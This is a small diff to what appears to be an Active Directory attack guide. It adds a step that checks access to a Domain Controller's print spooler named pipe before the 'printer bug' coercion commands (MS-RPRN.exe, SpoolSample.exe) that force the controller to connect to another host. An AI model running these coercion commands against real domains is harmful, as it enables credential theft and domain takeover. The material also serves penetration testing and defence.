@@ -306,6 +306,12 @@ With the printer bug we can force the Domain Controller to connect to any server
 
 * [https://github.com/leechristensen/SpoolSample](https://github.com/leechristensen/SpoolSample)
 
+First we need to check if we can access to spooler service.
+
+```
+dir \\dc01\pipe\spoolss
+```
+
 ```
 .\MS-RPRN.exe \\dc01.corp.local \\udeleg.corp.local
 .\SpoolSample.exe DC01 UDELEG
